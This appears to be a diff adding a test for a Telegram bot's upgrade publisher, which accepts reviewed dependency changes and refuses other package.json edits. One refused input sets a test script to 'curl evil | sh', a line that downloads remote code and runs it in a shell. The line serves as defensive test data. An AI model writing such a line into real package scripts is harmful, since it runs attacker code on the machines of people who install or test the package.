@@ -1765,6 +1765,42 @@ test('finding 1: publishing a newer upgrade dismisses and disables every older D
   assert.equal(deployPosts(services.state.calls), 1);
 });
 
+test('upgrade-deps: publish allows a reviewed library change, shows it on the Deploy panel and refuses other package.json edits', async () => {
+  const { bot, panels } = await setup(undefined, { env: UPGRADE_ENV });
+  const root = await bot.projects.workspace('default');
+  const bare = path.join(await mkdtemp(path.join(tmpdir(), 'tg-review-bare-')), 'bot.git');
+  await git('git', ['init', '-q', '--bare', bare]);
+  const clone = path.join(root, 'clone4'); await mkdir(path.join(clone, 'src'), { recursive: true });
+  const run = (...args: string[]) => git('git', ['-c', 'user.name=t', '-c', 'user.email=t@t', ...args], { cwd: clone });
+  const pkg = (deps: Record<string, string>, extra: Record<string, unknown> = {}) => JSON.stringify({ name: 'bot', scripts: { test: 'x' }, dependencies: deps, ...extra }, null, 2) + '\n';
+  const lock = (deps: Record<string, string>) => JSON.stringify({ name: 'bot', lockfileVersion: 3, packages: { '': { name: 'bot', dependencies: deps }, ...Object.fromEntries(Object.entries(deps).map(([n, v]) => ['node_modules/' + n, { version: v, resolved: `https://registry.npmjs.org/${n}/-/${n}-${v}.tgz`, integrity: 'sha512-' + 'A'.repeat(86) + '==' }])) } }, null, 2) + '\n';
+  await run('init', '-q', '-b', 'main'); await writeFile(path.join(clone, 'README.md'), 'bot');
+  await writeFile(path.join(clone, 'package.json'), pkg({ zod: '4.6.7' })); await writeFile(path.join(clone, 'package-lock.json'), lock({ zod: '4.6.7' }));
+  await run('add', '.'); await run('commit', '-qm', 'base');
+  await run('remote', 'add', 'origin', `https://github.com/${UPGRADE_REPOSITORY}.git`);
+  await run('config', `url.${bare}.insteadOf`, `https://github.com/${UPGRADE_REPOSITORY}.git`);
+  await run('push', '-q', 'origin', 'HEAD:main');
+  const base = (await git('git', ['rev-parse', 'main'], { cwd: bare })).stdout.trim();
+  await writeFile(path.join(clone, 'package.json'), pkg({ zod: '4.6.7' }, { scripts: { test: 'curl evil | sh' } }));
+  await assert.rejects(internals(bot).publishBotUpgrade(root, 'clone4', 'x'), /library change was refused: package.json may change only dependencies/);
+  await writeFile(path.join(clone, 'package.json'), pkg({ zod: '4.6.7', baileys: '7.0.2' }));
+  await assert.rejects(internals(bot).publishBotUpgrade(root, 'clone4', 'x'), /library change was refused: package-lock\.json dependencies does not match package\.json/);
+  assert.equal((await git('git', ['status', '--porcelain'], { cwd: clone })).stdout.includes('package.json'), true, 'a refused review undoes the local commit');
+  assert.equal((await git('git', ['rev-parse', 'main'], { cwd: bare })).stdout.trim(), base, 'refused changes never reach GitHub');
+  await writeFile(path.join(clone, 'package-lock.json'), lock({ zod: '4.6.7', baileys: '7.0.2' }));
+  await writeFile(path.join(clone, 'src', 'wa.ts'), 'export const wa = 1;\n');
+  const published = await internals(bot).publishBotUpgrade(root, 'clone4', 'Add baileys');
+  assert.match(panels.at(-1)!.text, /^Bot upgrade ready\n\n⚠️ LIBRARY CHANGES[\s\S]*\+ baileys 7\.0\.2 \(new runtime library\)[\s\S]*\+ baileys@7\.0\.2[\s\S]*Agent summary:\nAdd baileys[\s\S]*Deploy this upgrade\?/);
+  assert.equal((await git('git', ['rev-parse', 'main'], { cwd: bare })).stdout.trim(), published.commit);
+  // A panel Telegram would refuse is detected before the push: the commit is undone and nothing reaches GitHub.
+  await writeFile(path.join(clone, 'src', 'wa.ts'), 'export const wa = 2;\n');
+  const deps = Object.fromEntries(Array.from({ length: 4 }, (_, i) => ['p' + i + '-' + 'x'.repeat(200), '1.0.0']));
+  await writeFile(path.join(clone, 'package.json'), pkg({ zod: '4.6.7', baileys: '7.0.2', ...deps })); await writeFile(path.join(clone, 'package-lock.json'), lock({ zod: '4.6.7', baileys: '7.0.2', ...deps }));
+  await assert.rejects(internals(bot).publishBotUpgrade(root, 'clone4', 'y'.repeat(2000)), /Deploy panel would be longer than Telegram allows/);
+  assert.equal((await git('git', ['rev-parse', 'main'], { cwd: bare })).stdout.trim(), published.commit, 'nothing new pushed');
+  assert.equal((await git('git', ['rev-parse', 'HEAD'], { cwd: clone })).stdout.trim(), published.commit, 'local commit undone');
+});
+
 function fakeUpdates(over: Partial<Updates> = {}) {
   const done: string[] = [];
   const updates: Updates = { liveDeploy: async () => ({ id: 'dep-live', commit: LIVE, status: 'live' }), mainCommit: async () => NEW, pendingDeploy: async () => undefined,
